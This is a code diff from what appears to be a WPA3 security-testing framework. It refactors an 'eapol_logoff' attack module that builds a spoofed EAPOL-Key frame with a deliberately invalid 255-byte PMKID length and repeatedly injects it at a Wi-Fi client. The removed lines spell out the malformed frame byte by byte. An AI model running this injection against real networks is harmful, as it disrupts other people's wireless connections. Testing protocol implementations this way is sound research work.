@@ -1,11 +1,10 @@
 #include <nlohmann/json.hpp>
 #include <optional>
-#include <tins/llc.h>
-#include <tins/packet_sender.h>
-#include <tins/rawpdu.h>
-#include "net_parser/channel_defs.h"
-#include "net_parser/eap_defs.h"
+#include "net_parser/eap_builder.h"
+#include "net_parser/kde_defs.h"
+#include "net_parser/dot11/data.h"
 
+#include "attacks/mc_mitm/MonitorSocket.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/components/setup_connections.h"
 #include "ex_program/external_actors/ExternalConn.h"
@@ -20,63 +19,23 @@
 namespace wpa3_tester::eapol_logoff{
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 
-RadioTap get_malformed_eapol(const MacAddr &ap_mac, const MacAddr &sta_mac, const Channel &ap_channel){
-	// 802.11 Data/QoS frame
-	Dot11Data dot11(tins_mac(sta_mac), tins_mac(ap_mac));
-	dot11.addr3(tins_mac(ap_mac));
-	//dot11.addr4(sta_mac);
-	string eapol_hex = "02"    // Version: 802.1X-2004 (2)
-			"03"               // Type: Key (3)
-			"0075"             // Length: 117
-			"02"               // Key Descriptor Type: EAPOL RSN Key (2)
-			"0088"             // Key Information: 0x0088 -> EAPOL Msg1
-			"0010"             // Key Length: 16
-			"0000000000000005" // Replay Counter: 5
-			// WPA Key Nonce
-			"00000000000000000000000000000000" "00000000000000000000000000000000" "00000000000000000000000000000000"
-			// Key IV
-			"0000000000000000"                 // WPA Key RSC
-			"0000000000000000"                 // WPA Key ID
-			"00000000000000000000000000000000" // WPA Key MIC
-			"0016"                             // WPA Key Data Length: 22
-			//WPA Key Data
-			"dd"                                //Tag Number: Vendor Specific (221)
-			"ff"                                // Tag length: 255  <-- INVALID length !!!!
-			"000fac"                            // OUI: 00:0f:ac (Ieee 802.11)
-			"04"                                // Vendor Specific OUI Type: 4
-			"00000000000000000000000000000000"; // PMKID
+namespace {
+// Intentional malformed IE length (255) for the embedded PMKID KDE.
+constexpr uint8_t MALFORMED_KDE_LEN = 0xFF;
+constexpr uint64_t REPLAY_COUNTER = 5;
+}
 
-	vector<uint8_t> eapol_bytes;
-	for(size_t i = 0; i < eapol_hex.size(); i += 2){
-		string byte = eapol_hex.substr(i, 2);
-		eapol_bytes.push_back(static_cast<uint8_t>(strtol(byte.c_str(), nullptr, 16)));
-	}
-	while(eapol_bytes.size() < 8) eapol_bytes.push_back(0x00);
-
-	// Prepend SNAP bytes directly: OUI (3) + Type (2)
-	vector<uint8_t> snap_bytes = { 0x00, 0x00, 0x00, eap::ETHERTYPE_EAPOL_HI, eap::ETHERTYPE_EAPOL_LO };
-	eapol_bytes.insert(eapol_bytes.begin(), snap_bytes.begin(), snap_bytes.end());
-
-	RawPDU raw_eapol(eapol_bytes);
-	LLC llc(0xAA, 0xAA);
-
-	llc.inner_pdu(raw_eapol);
-	llc.type(LLC::UNNUMBERED);
-	llc.modifier_function(LLC::UI);
-	dot11.inner_pdu(llc);
-
-	//WLAN flags
-	dot11.from_ds(1); // From DS bit
-
-	RadioTap radiotap;
-	radiotap.flags(RadioTap::CFP);
-	radiotap.rate(2); // Rate in Mbps
-	radiotap.channel(dot11::channel_to_freq(ap_channel), RadioTap::CCK);
-
-	radiotap.inner_pdu(dot11);
-	return radiotap;
+frame_raw_t get_malformed_eapol(const MacAddr &ap_mac, const MacAddr &sta_mac){
+	const auto key_data = kde::make_pmkid_kde({}, MALFORMED_KDE_LEN);
+	const auto eapol = eap::make_eapol_key({
+		.protocol_version = eap::EAPOL_VERSION_2004,
+		.key_info_lo = static_cast<uint8_t>(eap::KI_LO_ACK | eap::KI_LO_TYPE),
+		.key_length = eap::EAPOL_KEY_LEN_CCMP_128,
+		.replay_counter = REPLAY_COUNTER,
+		.key_data = key_data,
+	});
+	return dot11::make_data_eapol_from_ap(ap_mac, sta_mac, eapol);
 }
 
 void setup_attack(RunStatus &rs){
@@ -91,16 +50,17 @@ void run_attack(RunStatus &rs){
 
 	const Channel channel = rs.get_actor("ap")->get_channel();
 
-	RadioTap radiotap =
-		get_malformed_eapol(rs.get_actor("ap").get(SK::mac),rs.get_actor("client").get(SK::mac), channel);
+	const frame_raw_t frame =
+		get_malformed_eapol(rs.get_actor("ap").get(SK::mac), rs.get_actor("client").get(SK::mac));
 
 	interruptible_sleep(chrono::seconds(att_cfg.at("sleep_before_sec")));
 
-	PacketSender sender{rs.get_actor("attacker").get(SK::iface)};
+	const MonitorSocket sender(rs.get_actor("attacker").get(SK::iface),
+		rs.get_actor("attacker").get(SK::netns));
 
 	const auto end_time = chrono::steady_clock::now() + chrono::seconds(att_cfg.at("attack_time"));
 	while(chrono::steady_clock::now() < end_time){
-		sender.send(radiotap);
+		sender.send(frame, channel);
 		interruptible_sleep(chrono::milliseconds(att_cfg.at("ms_interval")));
 	}
 	interruptible_sleep(chrono::seconds(att_cfg.at("sleep_after_sec"))); //to check connection after attack
